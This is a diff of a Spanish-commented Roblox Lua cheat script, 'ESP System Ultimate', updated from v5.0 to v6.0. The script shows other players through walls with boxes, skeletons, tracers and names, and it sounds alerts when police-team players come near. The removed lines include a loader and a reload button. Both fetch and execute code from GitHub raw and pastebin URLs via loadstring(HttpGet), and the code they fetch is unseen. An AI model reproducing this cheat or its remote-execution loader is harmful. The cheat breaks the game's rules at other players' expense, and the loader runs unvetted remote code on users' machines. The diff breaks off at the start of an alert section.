@@ -1,44 +1,9 @@
 -- ============================================================================
--- 🚔 ESP SYSTEM ULTIMATE v5.0 + WinterTime Loader
--- COMBINED SCRIPT
+-- 🚔 ESP SYSTEM ULTIMATE v6.0 — PERFORMANCE UPDATE
+-- Optimización + Auto-Detector FPS + Modo Potato
 -- Hecho por Hosito 171
 -- ============================================================================
 
--- ============================================================================
--- 🧊 WINTERTIME LOADER (se carga en background)
--- ============================================================================
-task.spawn(function()
-	local WinterTime_Updating = false
-
-	local function Is_Updating()
-		pcall(function()
-			loadstring(game:HttpGet("https://raw.githubusercontent.com/Nosssa/NossLock/main/WinterTimeCURRENTLYUPDATING"))()
-		end)
-	end
-
-	local function _Allow()
-		pcall(function()
-			loadstring(game:HttpGet("https://raw.githubusercontent.com/Nosssa/NossLock/main/WinterTimeBOOTSTRAPPER"))()
-		end)
-	end
-
-	if WinterTime_Updating == false then
-		_Allow()
-	elseif WinterTime_Updating == true then
-		Is_Updating()
-	end
-
-	-- Cargar segundo loader
-	pcall(function()
-		loadstring(game:HttpGet("https://pastebin.com/raw/VXP2HQVf"))()
-	end)
-
-	print("[Hosito171] 🧊 WinterTime cargado")
-end)
-
--- ============================================================================
--- 🧹 ANTI-DUPLICACIÓN — ESP SYSTEM
--- ============================================================================
 if _G.ESPSystemUltimate then
 	local old = _G.ESPSystemUltimate
 	if old.State then old.State.Running = false end
@@ -75,26 +40,21 @@ pcall(function()
 end)
 
 print("═══════════════════════════════════════════")
-print("  🚔 ESP System Ultimate v5.0 + WinterTime")
+print("  🚔 ESP System Ultimate v6.0 - PERFORMANCE")
 print("  Hecho por Hosito 171")
 print("═══════════════════════════════════════════")
 
--- ============================================================================
--- SERVICIOS
--- ============================================================================
 local Players = game:GetService("Players")
 local RunService = game:GetService("RunService")
 local TweenService = game:GetService("TweenService")
 local UserInputService = game:GetService("UserInputService")
 local CoreGui = game:GetService("CoreGui")
 local SoundService = game:GetService("SoundService")
+local Lighting = game:GetService("Lighting")
 
 local LocalPlayer = Players.LocalPlayer
 local Camera = workspace.CurrentCamera
 
--- ============================================================================
--- 🎨 COLORES POR EQUIPO
--- ============================================================================
 local TEAM_COLORS = {
 	["ciudadano"]           = { color = Color3.fromRGB(0, 220, 0),   cat = "civilian",  name = "Ciudadano" },
 	["ciudadanos"]          = { color = Color3.fromRGB(0, 220, 0),   cat = "civilian",  name = "Ciudadano" },
@@ -108,12 +68,8 @@ local TEAM_COLORS = {
 	["police"]              = { color = Color3.fromRGB(0, 160, 255), cat = "authority", name = "Police" },
 	["fbi"]                 = { color = Color3.fromRGB(0, 30, 150),  cat = "authority", name = "FBI" },
 }
-
 local DEFAULT_COLOR = Color3.fromRGB(200, 200, 200)
 
--- ============================================================================
--- 🔊 SONIDOS POR EQUIPO
--- ============================================================================
 local TEAM_SOUNDS = {
 	["policia"]             = "rbxassetid://94518817071888",
 	["policía"]             = "rbxassetid://94518817071888",
@@ -124,12 +80,18 @@ local TEAM_SOUNDS = {
 	["border"]              = "rbxassetid://109294763696757",
 	["fbi"]                 = "rbxassetid://92447638756988",
 }
-
 local SOUND_DEFAULT = "rbxassetid://94518817071888"
 
 -- ============================================================================
--- ESTADO
+-- ⚙ MODOS DE RENDIMIENTO
 -- ============================================================================
+local PERF_MODES = {
+	Ultra    = { frameSkip = 1, maxDist = 2000, updateRate = 0.5 },
+	Medium   = { frameSkip = 2, maxDist = 1000, updateRate = 1.0 },
+	Low      = { frameSkip = 3, maxDist = 500,  updateRate = 1.5 },
+	Potato   = { frameSkip = 5, maxDist = 300,  updateRate = 2.0 },
+}
+
 local State = {
 	Running = true,
 	MyCategory = nil,
@@ -137,6 +99,15 @@ local State = {
 	ESPData = {},
 	LastNotified = {},
 	ActiveNotifications = {},
+
+	-- Performance tracking
+	FPS = 60,
+	FPSHistory = {},
+	ScriptFPS = 60,
+	FrameCounter = 0,
+	LowFPSWarned = false,
+	PotatoModeActive = false,
+	OriginalGraphics = nil,
 
 	Settings = {
 		HighlightESP    = true,
@@ -153,6 +124,12 @@ local State = {
 		MaxESPDistance  = 800,
 		DebugMode       = true,
 		SoundVolume     = 2,
+
+		-- 🆕 Performance settings
+		PerformanceMode  = "Medium",       -- Ultra / Medium / Low / Potato
+		AutoFPSDetector  = true,           -- Detecta lag automáticamente
+		AutoDisableLag   = true,           -- Desactiva cosas si hay lag
+		ShowFPSCounter   = true,           -- Mostrar contador de FPS
 	},
 }
 
@@ -160,7 +137,7 @@ local Connections = {}
 local ScreenGui, ESPCanvas
 
 _G.ESPSystemUltimate = {
-	State = State, Connections = Connections, ScreenGui = nil, Version = "5.0",
+	State = State, Connections = Connections, ScreenGui = nil, Version = "6.0",
 }
 
 -- ============================================================================
@@ -187,17 +164,7 @@ local function reproducirSonidoAlerta(teamName)
 			s.Parent = SoundService
 			local t = tick()
 			while not s.IsLoaded and (tick() - t) < 3 do task.wait(0.1) end
-			if s.IsLoaded then
-				s:Play()
-				print("[ESPUlt] 🔊 Sonido: " .. (teamName or "default"))
-			else
-				local fb = Instance.new("Sound")
-				fb.SoundId = "rbxasset://sounds/electronicpingshort.wav"
-				fb.Volume = State.Settings.SoundVolume
-				fb.PlayOnRemove = true
-				fb.Parent = SoundService
-				fb:Destroy()
-			end
+			if s.IsLoaded then s:Play() end
 			task.wait(6)
 			if s then s:Destroy() end
 		end)
@@ -208,13 +175,11 @@ task.spawn(function()
 	for _, id in pairs(TEAM_SOUNDS) do
 		pcall(function()
 			local s = Instance.new("Sound")
-			s.SoundId = id
-			s.Volume = 0
+			s.SoundId = id; s.Volume = 0
 			s.Parent = SoundService
 			task.delay(15, function() if s then s:Destroy() end end)
 		end)
 	end
-	print("[ESPUlt] ✅ Sonidos pre-cargados")
 end)
 
 -- ============================================================================
@@ -275,16 +240,103 @@ local function worldToScreen(pos)
 end
 
 -- ============================================================================
+-- 🥔 MODO POTATO — Baja gráficos del juego
+-- ============================================================================
+local function activarModoPotato()
+	if State.PotatoModeActive then return end
+	State.PotatoModeActive = true
+
+	-- Guardar valores originales
+	State.OriginalGraphics = {
+		GlobalShadows = Lighting.GlobalShadows,
+		FogEnd = Lighting.FogEnd,
+		Brightness = Lighting.Brightness,
+		Ambient = Lighting.Ambient,
+		EnvironmentDiffuseScale = Lighting.EnvironmentDiffuseScale,
+		EnvironmentSpecularScale = Lighting.EnvironmentSpecularScale,
+	}
+
+	pcall(function()
+		-- Bajar iluminación pesada
+		Lighting.GlobalShadows = false
+		Lighting.FogEnd = 300
+		Lighting.Brightness = 1
+		Lighting.EnvironmentDiffuseScale = 0
+		Lighting.EnvironmentSpecularScale = 0
+
+		-- Remover efectos pesados
+		for _, obj in ipairs(Lighting:GetChildren()) do
+			if obj:IsA("BlurEffect") or obj:IsA("SunRaysEffect")
+				or obj:IsA("BloomEffect") or obj:IsA("DepthOfFieldEffect")
+				or obj:IsA("ColorCorrectionEffect") then
+				obj.Enabled = false
+			end
+		end
+
+		-- Bajar terrain quality
+		local terrain = workspace:FindFirstChildOfClass("Terrain")
+		if terrain then
+			terrain.WaterWaveSize = 0
+			terrain.WaterWaveSpeed = 0
+			terrain.WaterReflectance = 0
+			terrain.WaterTransparency = 1
+		end
+
+		-- Ocultar partículas y decals en objetos lejanos
+		task.spawn(function()
+			for _, obj in ipairs(workspace:GetDescendants()) do
+				if obj:IsA("ParticleEmitter") or obj:IsA("Trail") or obj:IsA("Smoke") or obj:IsA("Fire") then
+					obj.Enabled = false
+				elseif obj:IsA("Decal") or obj:IsA("Texture") then
+					if obj.Parent and obj.Parent:IsA("BasePart") then
+						local hrp = LocalPlayer.Character and LocalPlayer.Character:FindFirstChild("HumanoidRootPart")
+						if hrp and (obj.Parent.Position - hrp.Position).Magnitude > 100 then
+							obj.Transparency = 1
+						end
+					end
+				end
+			end
+		end)
+	end)
+
+	print("[ESPUlt] 🥔 Modo Potato ACTIVADO")
+end
+
+local function desactivarModoPotato()
+	if not State.PotatoModeActive then return end
+	State.PotatoModeActive = false
+
+	pcall(function()
+		if State.OriginalGraphics then
+			Lighting.GlobalShadows = State.OriginalGraphics.GlobalShadows
+			Lighting.FogEnd = State.OriginalGraphics.FogEnd
+			Lighting.Brightness = State.OriginalGraphics.Brightness
+			Lighting.Ambient = State.OriginalGraphics.Ambient
+			Lighting.EnvironmentDiffuseScale = State.OriginalGraphics.EnvironmentDiffuseScale
+			Lighting.EnvironmentSpecularScale = State.OriginalGraphics.EnvironmentSpecularScale
+		end
+		for _, obj in ipairs(Lighting:GetChildren()) do
+			if obj:IsA("BlurEffect") or obj:IsA("SunRaysEffect")
+				or obj:IsA("BloomEffect") or obj:IsA("DepthOfFieldEffect")
+				or obj:IsA("ColorCorrectionEffect") then
+				obj.Enabled = true
+			end
+		end
+	end)
+
+	print("[ESPUlt] 🥔 Modo Potato DESACTIVADO")
+end
+
+-- ============================================================================
 -- SCREENGUI
 -- ============================================================================
 ScreenGui = Instance.new("ScreenGui")
-ScreenGui.Name = "ESPSystemUltimate_v50_Hosito171"
+ScreenGui.Name = "ESPSystemUltimate_v60"
 ScreenGui.ResetOnSpawn = false
 ScreenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
 ScreenGui.IgnoreGuiInset = true
 ScreenGui.DisplayOrder = 999999
 ScreenGui.Parent = getGuiParent()
-
 _G.ESPSystemUltimate.ScreenGui = ScreenGui
 
 ESPCanvas = Instance.new("Frame")
@@ -299,12 +351,40 @@ local NotifContainer = crear("Frame", {
 	Position = UDim2.new(1, -360, 0, 20),
 	BackgroundTransparency = 1,
 })
+crear("UIListLayout", {
+	Parent = NotifContainer, Padding = UDim.new(0, 10),
+	VerticalAlignment = Enum.VerticalAlignment.Top,
+	SortOrder = Enum.SortOrder.LayoutOrder,
+})
 
-local NotifLayout = Instance.new("UIListLayout")
-NotifLayout.Padding = UDim.new(0, 10)
-NotifLayout.VerticalAlignment = Enum.VerticalAlignment.Top
-NotifLayout.SortOrder = Enum.SortOrder.LayoutOrder
-NotifLayout.Parent = NotifContainer
+-- ============================================================================
+-- 📊 FPS COUNTER (esquina superior izquierda)
+-- ============================================================================
+local FPSCounter = crear("Frame", {
+	Parent = ScreenGui, Size = UDim2.new(0, 130, 0, 44),
+	Position = UDim2.new(0, 340, 0, 10),
+	BackgroundColor3 = Color3.fromRGB(15, 18, 26),
+	BackgroundTransparency = 0.2, BorderSizePixel = 0,
+})
+addCorner(FPSCounter, 8)
+local fpsStroke = Instance.new("UIStroke")
+fpsStroke.Color = Color3.fromRGB(100, 200, 100); fpsStroke.Thickness = 1; fpsStroke.Transparency = 0.4
+fpsStroke.Parent = FPSCounter
+addPadding(FPSCounter, 6, 10, 6, 10)
+
+local FPSLabel = crear("TextLabel", {
+	Parent = FPSCounter, Size = UDim2.new(1, 0, 0, 14),
+	BackgroundTransparency = 1, Text = "FPS: -- | Script: --",
+	TextColor3 = Color3.fromRGB(100, 255, 100), TextSize = 11,
+	Font = Enum.Font.Code, TextXAlignment = Enum.TextXAlignment.Left,
+})
+
+local PerfLabel = crear("TextLabel", {
+	Parent = FPSCounter, Size = UDim2.new(1, 0, 0, 14), Position = UDim2.new(0, 0, 0, 16),
+	BackgroundTransparency = 1, Text = "Mode: Medium",
+	TextColor3 = Color3.fromRGB(160, 170, 195), TextSize = 10,
+	Font = Enum.Font.Code, TextXAlignment = Enum.TextXAlignment.Left,
+})
 
 -- ============================================================================
 -- DEBUG PANEL
@@ -316,16 +396,14 @@ local DebugPanel = crear("Frame", {
 	BackgroundTransparency = 0.15, BorderSizePixel = 0,
 })
 addCorner(DebugPanel, 8)
-
 local dStroke = Instance.new("UIStroke")
 dStroke.Color = Color3.fromRGB(100, 140, 255); dStroke.Thickness = 1; dStroke.Transparency = 0.4
 dStroke.Parent = DebugPanel
-
 addPadding(DebugPanel, 8, 12, 8, 12)
 
 crear("TextLabel", {
 	Parent = DebugPanel, Size = UDim2.new(1, 0, 0, 16),
-	BackgroundTransparency = 1, Text = "🐛 DEBUG PANEL · Hosito171",
+	BackgroundTransparency = 1, Text = "🐛 DEBUG PANEL · v6.0",
 	TextColor3 = Color3.fromRGB(100, 140, 255), TextSize = 11,
 	Font = Enum.Font.GothamBold, TextXAlignment = Enum.TextXAlignment.Left,
 })
@@ -339,7 +417,7 @@ local DebugMyTeam = crear("TextLabel", {
 
 local DebugAuths = crear("TextLabel", {
 	Parent = DebugPanel, Size = UDim2.new(1, 0, 0, 14), Position = UDim2.new(0, 0, 0, 36),
-	BackgroundTransparency = 1, Text = "Autoridades totales: 0",
+	BackgroundTransparency = 1, Text = "Autoridades: 0",
 	TextColor3 = Color3.fromRGB(255, 200, 80), TextSize = 10,
 	Font = Enum.Font.Code, TextXAlignment = Enum.TextXAlignment.Left,
 })
@@ -360,7 +438,7 @@ local DebugStatus = crear("TextLabel", {
 
 local DebugESPs = crear("TextLabel", {
 	Parent = DebugPanel, Size = UDim2.new(1, 0, 0, 14), Position = UDim2.new(0, 0, 0, 84),
-	BackgroundTransparency = 1, Text = "ESPs activos: 0 | WinterTime: 🧊",
+	BackgroundTransparency = 1, Text = "ESPs: 0 | Potato: OFF",
 	TextColor3 = Color3.fromRGB(140, 148, 165), TextSize = 10,
 	Font = Enum.Font.Code, TextXAlignment = Enum.TextXAlignment.Left,
 })
@@ -373,6 +451,7 @@ local TH = {
 	Card = Color3.fromRGB(26, 30, 40), CardHover = Color3.fromRGB(34, 38, 50),
 	Accent = Color3.fromRGB(100, 140, 255), AccGreen = Color3.fromRGB(80, 200, 100),
 	AccRed = Color3.fromRGB(255, 90, 90), AccYellow = Color3.fromRGB(255, 200, 80),
+	AccOrange = Color3.fromRGB(255, 150, 60),
 	Text = Color3.fromRGB(235, 238, 250), TextDim = Color3.fromRGB(140, 148, 165),
 	TextMuted = Color3.fromRGB(100, 108, 125), Border = Color3.fromRGB(40, 44, 58),
 	TogOff = Color3.fromRGB(55, 58, 70), TogOn = Color3.fromRGB(100, 140, 255),
@@ -382,8 +461,8 @@ local TH = {
 -- MENÚ
 -- ============================================================================
 local MenuFrame = crear("Frame", {
-	Parent = ScreenGui, Size = UDim2.new(0, 310, 0, 620),
-	Position = UDim2.new(0, 18, 0.5, -310),
+	Parent = ScreenGui, Size = UDim2.new(0, 320, 0, 660),
+	Position = UDim2.new(0, 18, 0.5, -330),
 	BackgroundColor3 = TH.BG, BorderSizePixel = 0,
 	ClipsDescendants = true, Active = true,
 })
@@ -395,8 +474,8 @@ menuStroke.Color = TH.Border; menuStroke.Thickness = 1; menuStroke.Parent = Menu
 MenuFrame.Size = UDim2.new(0, 0, 0, 0)
 MenuFrame.Position = UDim2.new(0, 18, 0.5, 0)
 tw(MenuFrame, 0.45, {
-	Size = UDim2.new(0, 310, 0, 620),
-	Position = UDim2.new(0, 18, 0.5, -310),
+	Size = UDim2.new(0, 320, 0, 660),
+	Position = UDim2.new(0, 18, 0.5, -330),
 }, Enum.EasingStyle.Back)
 
 local Header = crear("Frame", {
@@ -423,13 +502,13 @@ crear("TextLabel", {
 
 crear("TextLabel", {
 	Parent = Header, Size = UDim2.new(0, 180, 0, 18), Position = UDim2.new(0, 40, 0, 8),
-	BackgroundTransparency = 1, Text = "ESP + WinterTime", TextColor3 = TH.Text,
+	BackgroundTransparency = 1, Text = "ESP System Ultimate", TextColor3 = TH.Text,
 	TextSize = 13, Font = Enum.Font.GothamBold, TextXAlignment = Enum.TextXAlignment.Left,
 })
 
 crear("TextLabel", {
-	Parent = Header, Size = UDim2.new(0, 140, 0, 14), Position = UDim2.new(0, 40, 0, 26),
-	BackgroundTransparency = 1, Text = "v5.0 · Hosito171", TextColor3 = TH.TextMuted,
+	Parent = Header, Size = UDim2.new(0, 180, 0, 14), Position = UDim2.new(0, 40, 0, 26),
+	BackgroundTransparency = 1, Text = "v6.0 · Performance", TextColor3 = TH.TextMuted,
 	TextSize = 10, Font = Enum.Font.Gotham, TextXAlignment = Enum.TextXAlignment.Left,
 })
 
@@ -470,11 +549,9 @@ local function crearSeccion(orden, texto, icono)
 end
 
 local linePool = {}
-
 local function limpiarTodasLasLineas()
 	for _, line in ipairs(linePool) do
-		line._used = false
-		line.Visible = false
+		line._used = false; line.Visible = false
 	end
 end
 
@@ -525,7 +602,7 @@ local function crearToggle(orden, titulo, settingKey, desc, onChange)
 		tw(knob, 0.2, {Position = UDim2.new(0, estado and 20 or 2, 0.5, -7)})
 
 		if settingKey == "DebugMode" then DebugPanel.Visible = estado end
-
+		if settingKey == "ShowFPSCounter" then FPSCounter.Visible = estado end
 		if settingKey == "SkeletonESP" or settingKey == "BoxESP"
 			or settingKey == "HeadDot" or settingKey == "Tracers" then
 			limpiarTodasLasLineas()
@@ -605,94 +682,157 @@ local function crearSlider(orden, titulo, minV, maxV, valInit, settingKey, sufij
 	end)
 end
 
+-- 🆕 SELECTOR DE MODO (botones cíclicos)
+local function crearSelectorModo(orden)
+	local card = crear("Frame", {
+		Parent = Content, Size = UDim2.new(1, 0, 0, 62),
+		BackgroundColor3 = TH.Card, BorderSizePixel = 0, LayoutOrder = orden,
+	})
+	addCorner(card, 8)
+
+	crear("TextLabel", {
+		Parent = card, Size = UDim2.new(1, -24, 0, 16), Position = UDim2.new(0, 12, 0, 6),
+		BackgroundTransparency = 1, Text = "⚙ Modo de Rendimiento", TextColor3 = TH.Text,
+		TextSize = 12, Font = Enum.Font.GothamSemibold, TextXAlignment = Enum.TextXAlignment.Left,
+	})
+
+	local descLabel = crear("TextLabel", {
+		Parent = card, Size = UDim2.new(1, -24, 0, 12), Position = UDim2.new(0, 12, 0, 22),
+		BackgroundTransparency = 1, Text = "Balance entre calidad y FPS",
+		TextColor3 = TH.TextMuted, TextSize = 9, Font = Enum.Font.Gotham,
+		TextXAlignment = Enum.TextXAlignment.Left,
+	})
+
+	local btnHolder = crear("Frame", {
+		Parent = card, Size = UDim2.new(1, -24, 0, 24), Position = UDim2.new(0, 12, 0, 36),
+		BackgroundTransparency = 1,
+	})
+
+	crear("UIListLayout", {
+		Parent = btnHolder, FillDirection = Enum.FillDirection.Horizontal,
+		Padding = UDim.new(0, 4), SortOrder = Enum.SortOrder.LayoutOrder,
+	})
+
+	local modos = { "Ultra", "Medium", "Low", "Potato" }
+	local colores = { TH.AccGreen, TH.Accent, TH.AccYellow, TH.AccOrange }
+	local botones = {}
+
+	for i, modo in ipairs(modos) do
+		local btn = crear("TextButton", {
+			Parent = btnHolder, Size = UDim2.new(0.25, -3, 1, 0),
+			BackgroundColor3 = State.Settings.PerformanceMode == modo and colores[i] or TH.TogOff,
+			BorderSizePixel = 0, Text = modo, TextColor3 = Color3.fromRGB(255, 255, 255),
+			TextSize = 10, Font = Enum.Font.GothamBold, AutoButtonColor = false,
+			LayoutOrder = i,
+		})
+		addCorner(btn, 6)
+		botones[modo] = { btn = btn, color = colores[i] }
+	end
+
+	local function actualizarBtns()
+		for m, data in pairs(botones) do
+			if m == State.Settings.PerformanceMode then
+				tw(data.btn, 0.2, {BackgroundColor3 = data.color})
+			else
+				tw(data.btn, 0.2, {BackgroundColor3 = TH.TogOff})
+			end
+		end
+	end
+
+	for modo, data in pairs(botones) do
+		data.btn.MouseButton1Click:Connect(function()
+			State.Settings.PerformanceMode = modo
+			actualizarBtns()
+			PerfLabel.Text = "Mode: " .. modo
+			print("[ESPUlt] ⚙ Modo cambiado a: " .. modo)
+
+			-- Activar Potato Mode del juego si es modo Potato
+			if modo == "Potato" then
+				activarModoPotato()
+			else
+				desactivarModoPotato()
+			end
+		end)
+	end
+end
+
 -- ============================================================================
 -- CONSTRUIR MENÚ
 -- ============================================================================
-crearSeccion(1, "ESP MODES", "👁")
-crearToggle(2, "🔆 Highlight ESP", "HighlightESP", "Contorno brillante en jugadores")
-crearToggle(3, "📦 Box ESP", "BoxESP", "Cuadro 2D alrededor")
-crearToggle(4, "🦴 Skeleton ESP", "SkeletonESP", "Huesos del personaje")
-crearToggle(5, "🎯 Head Dot", "HeadDot", "Punto en la cabeza")
-crearToggle(6, "📍 Tracers", "Tracers", "Líneas hacia jugadores")
+crearSeccion(1, "PERFORMANCE ⚡", "🎮")
+crearSelectorModo(2)
+crearToggle(3, "🔍 Auto-Detector FPS", "AutoFPSDetector", "Detecta lag y sugiere modo Potato")
+crearToggle(4, "🛡 Auto-Desactivar en Lag", "AutoDisableLag", "Apaga Skeleton/Tracers si hay lag")
+crearToggle(5, "📊 Mostrar Contador FPS", "ShowFPSCounter", "Panel de FPS en pantalla")
 
-crearSeccion(7, "INFO DISPLAY", "📛")
-crearToggle(8, "📛 Names & Teams", "NamesESP", "Nombre y equipo flotante")
-crearToggle(9, "📏 Distance", "DistanceESP", "Distancia en studs")
-crearToggle(10, "👥 Enemies Only", "TeamCheckOnly", "Solo mostrar enemigos")
+crearSeccion(6, "ESP MODES", "👁")
+crearToggle(7, "🔆 Highlight ESP", "HighlightESP", "Contorno brillante")
+crearToggle(8, "📦 Box ESP", "BoxESP", "Cuadro 2D (afecta FPS)")
+crearToggle(9, "🦴 Skeleton ESP", "SkeletonESP", "Huesos (MUY afecta FPS)")
+crearToggle(10, "🎯 Head Dot", "HeadDot", "Punto en la cabeza")
+crearToggle(11, "📍 Tracers", "Tracers", "Líneas (afecta FPS)")
 
-crearSeccion(11, "SLIDERS", "🎚")
-crearSlider(12, "Max ESP Distance", 100, 2000, 800, "MaxESPDistance", " studs")
-crearSlider(13, "Alert Radius", 30, 200, 60, "DetectionRadius", " studs")
-crearSlider(14, "Sound Volume", 1, 10, 2, "SoundVolume", "")
+crearSeccion(12, "INFO DISPLAY", "📛")
+crearToggle(13, "📛 Names & Teams", "NamesESP", "Nombre y equipo flotante")
+crearToggle(14, "📏 Distance", "DistanceESP", "Distancia en studs")
+crearToggle(15, "👥 Enemies Only", "TeamCheckOnly", "Solo mostrar enemigos")
 
-crearSeccion(15, "ALERTS", "🚨")
-crearToggle(16, "⚠ Authority Alert", "AuthorityAlert", "Aviso de policía cerca")
-crearToggle(17, "🔊 Sound on Alert", "SoundOnAlert", "Reproducir sonido")
+crearSeccion(16, "SLIDERS", "🎚")
+crearSlider(17, "Max ESP Distance", 100, 2000, 800, "MaxESPDistance", " studs")
+crearSlider(18, "Alert Radius", 30, 200, 60, "DetectionRadius", " studs")
+crearSlider(19, "Sound Volume", 1, 10, 2, "SoundVolume", "")
+
+crearSeccion(20, "ALERTS", "🚨")
+crearToggle(21, "⚠ Authority Alert", "AuthorityAlert", "Aviso de policía cerca")
+crearToggle(22, "🔊 Sound on Alert", "SoundOnAlert", "Reproducir sonido")
 
 local testAlertBtn = crear("TextButton", {
 	Parent = Content, Size = UDim2.new(1, 0, 0, 36),
 	BackgroundColor3 = TH.AccGreen, BorderSizePixel = 0,
 	Text = "🧪 TEST ALERTA (rota equipos)", TextColor3 = Color3.fromRGB(255, 255, 255),
 	TextSize = 11, Font = Enum.Font.GothamBold, AutoButtonColor = false,
-	LayoutOrder = 18,
+	LayoutOrder = 23,
 })
 addCorner(testAlertBtn, 8)
 
-local testSoundBtn = crear("TextButton", {
+-- 🆕 Botón forzar Potato Mode
+local potatoBtn = crear("TextButton", {
 	Parent = Content, Size = UDim2.new(1, 0, 0, 36),
-	BackgroundColor3 = TH.AccYellow, BorderSizePixel = 0,
-	Text = "🔊 TEST SOLO SONIDO", TextColor3 = Color3.fromRGB(255, 255, 255),
+	BackgroundColor3 = TH.AccOrange, BorderSizePixel = 0,
+	Text = "🥔 FORZAR MODO POTATO (gráficos bajos)", TextColor3 = Color3.fromRGB(255, 255, 255),
 	TextSize = 11, Font = Enum.Font.GothamBold, AutoButtonColor = false,
-	LayoutOrder = 19,
+	LayoutOrder = 24,
 })
-addCorner(testSoundBtn, 8)
+addCorner(potatoBtn, 8)
 
--- 🧊 BOTÓN PARA RECARGAR WINTERTIME
-local reloadWinterBtn = crear("TextButton", {
-	Parent = Content, Size = UDim2.new(1, 0, 0, 36),
-	BackgroundColor3 = Color3.fromRGB(70, 130, 200), BorderSizePixel = 0,
-	Text = "🧊 RECARGAR WINTERTIME", TextColor3 = Color3.fromRGB(255, 255, 255),
-	TextSize = 11, Font = Enum.Font.GothamBold, AutoButtonColor = false,
-	LayoutOrder = 20,
-})
-addCorner(reloadWinterBtn, 8)
-
-reloadWinterBtn.MouseButton1Click:Connect(function()
-	print("[Hosito171] 🧊 Recargando WinterTime...")
-	task.spawn(function()
-		pcall(function()
-			loadstring(game:HttpGet("https://raw.githubusercontent.com/Nosssa/NossLock/main/WinterTimeBOOTSTRAPPER"))()
-		end)
-		pcall(function()
-			loadstring(game:HttpGet("https://pastebin.com/raw/VXP2HQVf"))()
-		end)
-	end)
+potatoBtn.MouseButton1Click:Connect(function()
+	if State.PotatoModeActive then
+		desactivarModoPotato()
+		potatoBtn.Text = "🥔 FORZAR MODO POTATO (gráficos bajos)"
+	else
+		activarModoPotato()
+		potatoBtn.Text = "✅ MODO POTATO ACTIVO (click para desactivar)"
+	end
 end)
 
-crearSeccion(21, "DEBUG", "🐛")
-crearToggle(22, "🐛 Debug Panel", "DebugMode", "Ver info en tiempo real")
+crearSeccion(25, "DEBUG", "🐛")
+crearToggle(26, "🐛 Debug Panel", "DebugMode", "Ver info en tiempo real")
 
-crearSeccion(23, "INFO", "ℹ")
+crearSeccion(27, "INFO", "ℹ")
 local creditCard = crear("Frame", {
-	Parent = Content, Size = UDim2.new(1, 0, 0, 60),
-	BackgroundColor3 = TH.Card, BorderSizePixel = 0, LayoutOrder = 24,
+	Parent = Content, Size = UDim2.new(1, 0, 0, 50),
+	BackgroundColor3 = TH.Card, BorderSizePixel = 0, LayoutOrder = 28,
 })
 addCorner(creditCard, 8)
 
 crear("TextLabel", {
-	Parent = creditCard, Size = UDim2.new(1, 0, 0, 18), Position = UDim2.new(0, 0, 0, 6),
+	Parent = creditCard, Size = UDim2.new(1, 0, 0, 18), Position = UDim2.new(0, 0, 0, 8),
 	BackgroundTransparency = 1, Text = "Hecho por Hosito 171",
 	TextColor3 = TH.Accent, TextSize = 12, Font = Enum.Font.GothamBold,
 })
 
-crear("TextLabel", {
-	Parent = creditCard, Size = UDim2.new(1, 0, 0, 14), Position = UDim2.new(0, 0, 0, 24),
-	BackgroundTransparency = 1, Text = "ESP System + WinterTime Loader",
-	TextColor3 = TH.TextMuted, TextSize = 10, Font = Enum.Font.Gotham,
-})
-
 local decorLine = crear("Frame", {
-	Parent = creditCard, Size = UDim2.new(1, -24, 0, 3), Position = UDim2.new(0, 12, 0, 44),
+	Parent = creditCard, Size = UDim2.new(1, -24, 0, 3), Position = UDim2.new(0, 12, 0, 32),
 	BackgroundColor3 = Color3.fromRGB(255, 255, 255), BorderSizePixel = 0,
 })
 addCorner(decorLine, 2)
@@ -733,7 +873,7 @@ end)
 local minimizado = false
 MinBtn.MouseButton1Click:Connect(function()
 	minimizado = not minimizado
-	tw(MenuFrame, 0.25, {Size = minimizado and UDim2.new(0, 310, 0, 52) or UDim2.new(0, 310, 0, 620)})
+	tw(MenuFrame, 0.25, {Size = minimizado and UDim2.new(0, 320, 0, 52) or UDim2.new(0, 320, 0, 660)})
 end)
 
 CloseBtn.MouseButton1Click:Connect(function()
@@ -762,8 +902,7 @@ local function actualizarESP3D(player)
 	local char = player.Character
 
 	if State.Settings.TeamCheckOnly and esMiEquipo(player) then
-		destruirTodoESPDelPlayer(userId)
-		return
+		destruirTodoESPDelPlayer(userId); return
 	end
 
 	local color = getColor(player)
@@ -772,8 +911,7 @@ local function actualizarESP3D(player)
 
 	if not State.ESPData[userId] then State.ESPData[userId] = {} end
 	local data = State.ESPData[userId]
-	data.character = char
-	data.color = color
+	data.character = char; data.color = color
 
 	if State.Settings.HighlightESP then
 		if not data.highlight or not data.highlight.Parent then
@@ -830,7 +968,6 @@ local function actualizarESP3D(player)
 				TextStrokeColor3 = Color3.fromRGB(0, 0, 0),
 			})
 		end
-
 		data.billboard = bb
 	else
 		if data.billboard then pcall(function() data.billboard:Destroy() end); data.billboard = nil end
@@ -890,8 +1027,17 @@ local BONES_R6 = {
 	{"Torso", "Left Leg"}, {"Torso", "Right Leg"},
 }
 
-Connections["RS"] = RunService.RenderStepped:Connect(function()
+-- ============================================================================
+-- 🔁 RENDER LOOP OPTIMIZADO (con Frame Skip)
+-- ============================================================================
+Connections["RS"] = RunService.RenderStepped:Connect(function(dt)
 	if not State.Running then return end
+
+	-- Frame skip según modo
+	State.FrameCounter = State.FrameCounter + 1
+	local perfMode = PERF_MODES[State.Settings.PerformanceMode]
+	if State.FrameCounter % perfMode.frameSkip ~= 0 then return end
+
 	Camera = workspace.CurrentCamera
 	resetLines()
 
@@ -905,6 +1051,9 @@ Connections["RS"] = RunService.RenderStepped:Connect(function()
 	local myHRP = myChar and myChar:FindFirstChild("HumanoidRootPart")
 	local screenBottom = Vector2.new(Camera.ViewportSize.X / 2, Camera.ViewportSize.Y)
 
+	-- Distancia dinámica: usar el menor entre setting y modo perf
+	local maxDist = math.min(State.Settings.MaxESPDistance, perfMode.maxDist)
+
 	for _, player in ipairs(Players:GetPlayers()) do
 		if player == LocalPlayer then continue end
 		local char = player.Character
@@ -916,8 +1065,11 @@ Connections["RS"] = RunService.RenderStepped:Connect(function()
 		local color = getColor(player)
 		local scrPos, onScreen, depth = worldToScreen(hrp.Position)
 		if depth <= 0 then continue end
+
 		local dist = myHRP and (hrp.Position - myHRP.Position).Magnitude or 999
-		if dist > State.Settings.MaxESPDistance then continue end
+
+		-- FILTRO DISTANCIA DINÁMICA
+		if dist > maxDist then continue end
 
 		local espData = State.ESPData[player.UserId]
 		if espData and espData.billboard and espData.billboard.Parent and State.Settings.DistanceESP then
@@ -988,17 +1140,173 @@ Connections["RS"] = RunService.RenderStepped:Connect(function()
 end)
 
 -- ============================================================================
--- CREAR ALERTA
